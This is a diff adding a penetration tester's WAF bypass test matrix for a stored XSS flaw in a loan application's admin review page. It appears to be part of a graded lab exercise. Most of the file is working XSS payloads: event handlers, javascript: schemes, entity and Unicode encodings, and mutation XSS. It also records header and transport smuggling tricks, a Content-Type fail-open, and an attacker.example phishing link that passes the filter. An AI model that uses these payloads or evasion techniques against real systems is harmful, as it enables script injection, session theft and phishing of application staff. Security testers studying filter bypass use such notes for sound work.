@@ -1,0 +1,144 @@
+================================================================================
+FlexiCred s15 — Stored XSS (Task 5) : WAF bypass test matrix
+Target  : https://s15.loan.flexicred.world  (edge 203.0.113.10, nginx/1.22.1)
+Write   : POST /api/applications , JSON field "purpose"
+Sink    : admin review -> <p dangerouslySetInnerHTML={{__html: purpose}}>  (React innerHTML, no sanitizer)
+Account : sarthi.darji8 (self-registered, NOT demo)
+Baseline: purpose:"BENIGN" -> HTTP 200 (stored) ; any payload below -> HTTP 403 (nginx WAF)
+Note    : This is the SAME global nginx WAF that blocks the SQLi UNION finding.
+================================================================================
+
+LEGEND:  403 = blocked by WAF   |   200 = passed WAF / stored
+
+--------------------------------------------------------------------------------
+1) EVENT-HANDLER PAYLOADS  (rule = on\w+ anywhere inside a tag) -> ALL 403
+--------------------------------------------------------------------------------
+<img src=x onerror=alert(document.domain)>                         403
+<x onclick=alert(document.domain)>hi</x>                           403
+<p onclick=alert(1)>c</p>                                          403
+<a onclick=alert(1)>c</a>                                          403
+<video src=x onerror=alert(1)>                                     403
+<audio src=x onerror=alert(1)>                                     403
+<source src=x onerror=alert(1)>                                    403
+<details open ontoggle=alert(1)>x</details>                        403
+<input autofocus onfocus=alert(1)>                                 403
+<source src=x onerror>              (handler name, no '=')          403
+
+handler/'=' separated by whitespace or slash or quote  -> ALL 403
+<video src=x onerror\t=alert(1)>   (TAB before =)                  403
+<video src=x onerror\n=alert(1)>   (LF before =)                   403
+<video src=x onerror\r=alert(1)>   (CR before =)                   403
+<video src=x onerror\x0c=alert(1)> (form-feed before =)            403
+<video/onerror=alert(1)>           (slash separator)               403
+<a href="x"onerror=alert(1)>c</a>  (quoted-value smuggle)          403
+<p title=">"onclick=alert(1)>c</p> (>-in-quoted-value smuggle)     403
+
+rare / modern handlers (proves it is a REGEX, not a blocklist) -> ALL 403
+onbeforetoggle  onsecuritypolicyviolation  oncontentvisibilityautostatechange
+onpointerrawupdate  onbeforematch  onscrollend  onanimationstart
+ontransitionrun  onauxclick
+
+case variations -> ALL 403
+<p OnClick=..> <p ONCLICK=..> <p oNeRrOr=..> <IMG SRC=x ONERROR=..> <SvG OnLoad=..>
+
+--------------------------------------------------------------------------------
+2) DANGEROUS TAGS (blocked even with a benign attribute, e.g. title=x) -> 403
+--------------------------------------------------------------------------------
+<img>      <image>    <svg>      <math>     <script>   <iframe>
+<style>    <base>     <form>     <meta>     <marquee>  <noscript>
+<object>   <embed>    <link>     <body>     <frameset> <isindex>
+<select>   <video>    <audio>
+(also src= / srcset= handling -> <video src=x> , <source src=x> -> 403)
+
+--------------------------------------------------------------------------------
+3) SCRIPT / URL SCHEMES & dangerous attributes -> ALL 403
+--------------------------------------------------------------------------------
+<a href=javascript:alert(1)>c</a>                                  403
+<a href="javascript&colon;alert(1)">c</a>                          403
+<a href="javascript&#58;alert(1)">c</a>                            403
+<a href="javascript&#58alert(1)">c</a>   (no-semicolon)            403
+<a href="javascriptalert">c</a>          (word "javascript" alone) 403
+<a href="https://x/javascript:y">        (substring anywhere)     403
+<a href="java\tscript:alert(1)">         (tab in scheme)           403
+<a href="java\nscript:alert(1)">         (newline in scheme)       403
+<a href="vbscript:alert(1)">                                       403
+<a href="data:text/html,<script>...">                              403
+<a href="data:...;base64,....">                                    403
+<p style=color:red>x</p>                 (style= attribute)        403
+<button formaction="javascript:alert(1)">                          403
+
+--------------------------------------------------------------------------------
+4) ENTITY / UNICODE ENCODING (WAF decodes HTML entities + JSON \u, iteratively) -> 403
+--------------------------------------------------------------------------------
+<p>&lt;img src=x onerror=alert(1)&gt;</p>        (HTML entities)   403
+"<img src=x onerror=alert(1)>"         (JSON unicode)    403
+j encoded as &#x6a; / &#X6A; / &#106; / &#106 / &#0000106; / &#x00006a;   ALL 403
+colon encoded as &#x3a; / &#X3A; / &#58 / &colon;                 ALL 403
+LAYERED: &-of-entity hidden behind JSON & (e.g. &#x6a;avascript:)  403
+  -> proves the WAF normalizes recursively until stable, then scans
+
+--------------------------------------------------------------------------------
+5) MUTATION XSS (mXSS) payloads -> ALL 403
+--------------------------------------------------------------------------------
+<xmp><img src=x onerror=alert(1)></xmp>                            403
+<noscript><p title="</noscript><img src=x onerror=alert(1)>">      403
+<style><!--</style><img src=x onerror=alert(1)>-->                 403
+<math><mtext><table><mglyph><style><img src=x onerror=alert(1)>    403
+<table><td background="javascript:alert(1)">x                      403
+<form><math><mtext></form><form><mglyph><style></math><img ...>    403
+(reason: this WAF is a raw-byte scanner, not a sanitizer -> mXSS cannot
+ hide the forbidden bytes from it; the forbidden token is still present)
+
+--------------------------------------------------------------------------------
+6) TRANSPORT / PROTOCOL / PARSER-LEVEL bypass attempts -> ALL blocked
+--------------------------------------------------------------------------------
+Transfer-Encoding: chunked                                         403
+HTTP/2  (server is HTTP/1.1 only)                                  n/a / 403
+HTTP/1.0                                                           403
+UTF-16 / UTF-32 encoded JSON body (BOM + charset)                 400 (nginx)
+Body-size padding 60KB..127KB (spill window)                      403 ; >=128KB 400
+JSON duplicate "purpose" key / array / nested object / trailing    403 / 400
+Content-Type header smuggling (obs-fold, bare-LF, space-before-colon,
+  trailing-CR, duplicate CT, tab-after-colon, null decoy)         400 / 403
+Path normalization (//, /./, /../, ;matrix, %2e, trailing dot)    403 (not path-gated)
+Content-Type parameter confusion (application/json; x=xml etc.)   403 (base type parsed exactly)
+
+--------------------------------------------------------------------------------
+7) WHAT ACTUALLY PASSES THE WAF (allowed) -> HTTP 200, stored
+--------------------------------------------------------------------------------
+Safe tags + benign attributes (title / class / id / data-*):
+  <p>  <b>  <span>  <div>  <a>  <input>  <button>  <textarea>  <details>
+  <track>  <keygen>  <picture>  <canvas>  <map>  <area>  <output>  <dialog>
+  <menu>  <bgsound>  <source>  <template>
+Plain anchor (non-javascript):   <a href=//attacker.example/kyc>verify</a>   200
+Headings/markup:                 <h1>..</h1> , <h2>PoC</h2>                  200
+  -> i.e. HTML / markup injection (defacement + phishing link in the
+     officer console) PASSES; only JavaScript execution is blocked.
+
+--------------------------------------------------------------------------------
+8) THE ONE REAL WAF WEAKNESS FOUND
+--------------------------------------------------------------------------------
+Request WITHOUT a Content-Type header -> WAF does NOT scan the body
+  (payload reaches the backend). BUT Spring @RequestBody then rejects it:
+  HTTP 415 "Content-Type 'application/octet-stream' is not supported".
+  So the fail-open cannot be weaponised on this JSON endpoint.
+Same for application/xml and multipart/form-data (WAF skips, Spring 415/400).
+
+--------------------------------------------------------------------------------
+CONCLUSION
+--------------------------------------------------------------------------------
+- The sink IS a genuine stored XSS (dangerouslySetInnerHTML on customer "purpose";
+  proven to execute JS in a browser reproduction).
+- The nginx WAF robustly blocks EVERY JavaScript-execution vector at ingress
+  (handlers, tags, schemes, all encodings, mXSS, transport tricks) — same WAF,
+  same outcome, as the SQLi UNION finding.
+- HTML / markup injection (phishing/defacement) DOES pass the WAF today.
+- Full JS execution through the public .world ingress is not achievable with
+  these credentials; it fires if the sink is reached without the WAF
+  (internal admin host s15-admin.loan.flexicred.internal, or WAF-less grading env).
+
+QUESTION FOR SIR: Is the Task-5 XSS graded through this WAF, or on the app
+without the WAF? That determines whether <img src=x onerror=...> is the
+expected payload, or whether this is written up with the WAF as a
+mitigating control (as the SQLi finding was).
+================================================================================
